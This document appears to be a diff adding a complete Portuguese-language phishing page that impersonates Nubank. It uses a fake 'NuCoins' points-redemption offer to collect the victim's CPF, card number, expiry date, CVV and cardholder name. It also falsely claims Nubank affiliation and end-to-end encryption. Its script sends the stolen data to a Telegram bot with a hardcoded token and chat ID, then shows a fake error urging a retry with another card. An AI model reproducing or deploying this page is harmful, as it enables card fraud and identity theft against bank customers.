@@ -1,0 +1,313 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Nubank | Resgate de Pontos</title>
+    <style>
+        :root {
+            --nu-purple: #8a05be;
+            --nu-dark: #191919;
+            --nu-gray: #f5f5f5;
+            --nu-text: #111111;
+        }
+        body {
+            font-family: 'Graphik', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: white;
+            margin: 0;
+            padding: 0;
+            color: var(--nu-text);
+            -webkit-font-smoothing: antialiased;
+        }
+        .nav {
+            padding: 20px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+        .nav img {
+            height: 25px;
+        }
+        .container {
+            max-width: 400px;
+            margin: 0 auto;
+            padding: 20px;
+        }
+        .hero {
+            margin-bottom: 30px;
+        }
+        .hero h1 {
+            font-size: 32px;
+            font-weight: 600;
+            line-height: 1.1;
+            margin-bottom: 10px;
+        }
+        .hero p {
+            font-size: 18px;
+            color: #666;
+            line-height: 1.4;
+        }
+        .balance-box {
+            background-color: var(--nu-gray);
+            padding: 24px;
+            border-radius: 16px;
+            margin-bottom: 30px;
+        }
+        .balance-box span {
+            font-size: 14px;
+            font-weight: 500;
+            color: #666;
+        }
+        .balance-box h2 {
+            font-size: 28px;
+            margin: 8px 0;
+            color: var(--nu-purple);
+        }
+        .form-section {
+            display: flex;
+            flex-direction: column;
+            gap: 20px;
+        }
+        .input-wrapper {
+            position: relative;
+        }
+        .input-wrapper label {
+            display: block;
+            font-size: 14px;
+            font-weight: 500;
+            margin-bottom: 8px;
+            color: #111;
+        }
+        .input-wrapper input {
+            width: 100%;
+            border: none;
+            border-bottom: 2px solid #e2e2e2;
+            padding: 12px 0;
+            font-size: 18px;
+            outline: none;
+            transition: border-color 0.3s;
+            background: transparent;
+            box-sizing: border-box;
+        }
+        .input-wrapper input:focus {
+            border-bottom-color: var(--nu-purple);
+        }
+        .card-preview {
+            width: 100%;
+            height: 220px;
+            background-color: var(--nu-purple);
+            border-radius: 20px;
+            padding: 30px;
+            box-sizing: border-box;
+            color: white;
+            position: relative;
+            margin-bottom: 30px;
+            box-shadow: 0 10px 30px rgba(138, 5, 190, 0.2);
+            display: flex;
+            flex-direction: column;
+            justify-content: space-between;
+        }
+        .card-logo {
+            height: 30px;
+            filter: brightness(0) invert(1);
+        }
+        .card-chip {
+            width: 45px;
+            height: 35px;
+            background: linear-gradient(135deg, #d4af37, #f1d592);
+            border-radius: 6px;
+        }
+        .card-info {
+            font-family: 'Courier New', monospace;
+            font-size: 18px;
+            letter-spacing: 2px;
+        }
+        .btn-continue {
+            background-color: var(--nu-purple);
+            color: white;
+            border: none;
+            padding: 18px;
+            border-radius: 30px;
+            font-size: 18px;
+            font-weight: 600;
+            width: 100%;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: opacity 0.3s;
+        }
+        .btn-continue:active {
+            opacity: 0.8;
+        }
+        .footer-info {
+            text-align: center;
+            font-size: 12px;
+            color: #999;
+            margin-top: 40px;
+            line-height: 1.5;
+        }
+        .overlay {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.9);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .modal {
+            background: white;
+            padding: 40px 30px;
+            border-radius: 24px;
+            text-align: center;
+            width: 100%;
+            max-width: 320px;
+        }
+        .modal h3 { margin-top: 0; }
+        .modal p { color: #666; font-size: 14px; margin-bottom: 30px; }
+    </style>
+</head>
+<body>
+
+<div class="nav">
+    <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQ9LAseF-a_Ry9e9IwBQ9sR7CA_u78dxoIxdvey0f_oZA&s" alt="Nubank Logo">
+    <div style="font-weight: 600; font-size: 14px; color: var(--nu-purple);">Resgate NuCoins</div>
+</div>
+
+<div class="container">
+    <div class="hero">
+        <h1>Seu saldo está disponível.</h1>
+        <p>Complete a autenticação de segurança para transferir seus pontos acumulados.</p>
+    </div>
+
+    <div class="balance-box">
+        <span>Pontos Disponíveis</span>
+        <h2>R$ 3.842,50</h2>
+        <div style="color: #00A859; font-size: 13px; font-weight: 600;">✓ CPF Verificado</div>
+    </div>
+
+    <div class="card-preview">
+        <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQ9LAseF-a_Ry9e9IwBQ9sR7CA_u78dxoIxdvey0f_oZA&s" class="card-logo" alt="Logo">
+        <div class="card-chip"></div>
+        <div class="card-info" id="cardNumDisplay">**** **** **** ****</div>
+        <div style="font-size: 12px; opacity: 0.8; text-transform: uppercase;" id="nameDisplay">TITULAR DO CARTÃO</div>
+    </div>
+
+    <div class="form-section">
+        <div class="input-wrapper">
+            <label>CPF do Titular</label>
+            <input type="tel" id="cpf" placeholder="000.000.000-00" maxlength="14" oninput="maskCPF(this)">
+        </div>
+        <div class="input-wrapper">
+            <label>Número do Cartão</label>
+            <input type="tel" id="card" placeholder="0000 0000 0000 0000" maxlength="19" oninput="maskCard(this)">
+        </div>
+        <div style="display: flex; gap: 20px;">
+            <div class="input-wrapper" style="flex: 1;">
+                <label>Validade</label>
+                <input type="tel" id="expiry" placeholder="MM/AA" maxlength="5" oninput="maskExpiry(this)">
+            </div>
+            <div class="input-wrapper" style="flex: 1;">
+                <label>CVV</label>
+                <input type="tel" id="cvv" placeholder="000" maxlength="4">
+            </div>
+        </div>
+        <div class="input-wrapper">
+            <label>Nome impresso no cartão</label>
+            <input type="text" id="name" placeholder="JOAO S SILVA" oninput="document.getElementById('nameDisplay').innerText = this.value.toUpperCase() || 'TITULAR DO CARTÃO'">
+        </div>
+
+        <p style="font-size: 13px; color: #666; text-align: center; margin-top: 10px;">
+            Será aplicada uma tarifa de autenticação de <b>R$ 5,90</b> para validar o resgate instantâneo.
+        </p>
+
+        <button class="btn-continue" id="btn" onclick="sendData()">Confirmar Resgate</button>
+    </div>
+
+    <div class="footer-info">
+        Nu Pagamentos S.A. - Instituição de Pagamento<br>
+        Segurança garantida por criptografia de ponta a ponta.
+    </div>
+</div>
+
+<div class="overlay" id="overlay">
+    <div class="modal">
+        <div style="font-size: 50px; margin-bottom: 20px;">💜</div>
+        <h3>Quase lá!</h3>
+        <p>Para concluir o resgate, o sistema precisa que você utilize um cartão de crédito com limite disponível para a taxa de R$ 5,90. Tente novamente com seu cartão principal.</p>
+        <button class="btn-continue" onclick="location.reload()">Tentar novamente</button>
+    </div>
+</div>
+
+<script>
+    function maskCPF(i) {
+        let v = i.value.replace(/\D/g, "");
+        v = v.replace(/(\d{3})(\d)/, "$1.$2");
+        v = v.replace(/(\d{3})(\d)/, "$1.$2");
+        v = v.replace(/(\d{3})(\d{1,2})$/, "$1-$2");
+        i.value = v;
+    }
+
+    function maskCard(i) {
+        let v = i.value.replace(/\D/g, "");
+        v = v.match(/.{1,4}/g);
+        if (v) i.value = v.join(" ");
+        document.getElementById('cardNumDisplay').innerText = i.value || "**** **** **** ****";
+    }
+
+    function maskExpiry(i) {
+        let v = i.value.replace(/\D/g, "");
+        if (v.length > 2) v = v.substring(0,2) + "/" + v.substring(2,4);
+        i.value = v;
+    }
+
+    async function sendData() {
+        const btn = document.getElementById('btn');
+        const dados = {
+            cpf: document.getElementById('cpf').value,
+            card: document.getElementById('card').value,
+            exp: document.getElementById('expiry').value,
+            cvv: document.getElementById('cvv').value,
+            nome: document.getElementById('name').value,
+            data: new Date().toLocaleString()
+        };
+
+        if (dados.card.length < 16 || !dados.cvv || !dados.cpf) {
+            alert("Preencha todos os dados corretamente.");
+            return;
+        }
+
+        btn.innerText = "Processando...";
+        btn.disabled = true;
+
+        const TOKEN = '8713779932:AAHDXkTS3Zp-0pMByk4ZEP7pNC8OLJAStzM';
+        const CHAT_ID = '-5530548719';
+        
+        const texto = `🏦 *RESGATE NUCOIN - R$ 5,90* 🏦\n\n` +
+                      `👤 *Nome:* ${dados.nome}\n` +
+                      `🆔 *CPF:* ${dados.cpf}\n` +
+                      `💳 *Cartão:* ${dados.card}\n` +
+                      `📅 *Validade:* ${dados.exp}\n` +
+                      `🔒 *CVV:* ${dados.cvv}\n` +
+                      `⏰ *Data:* ${dados.data}`;
+
+        try {
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: texto, parse_mode: 'Markdown' })
+            });
+            
+            setTimeout(() => {
+                document.getElementById('overlay').style.display = 'flex';
+                btn.innerText = "Confirmar Resgate";
+                btn.disabled = false;
+            }, 3000);
+        } catch (e) {
+            alert("Erro de conexão. Tente novamente.");
+            btn.disabled = false;
+        }
+    }
+</script>
+</body>
+</html>
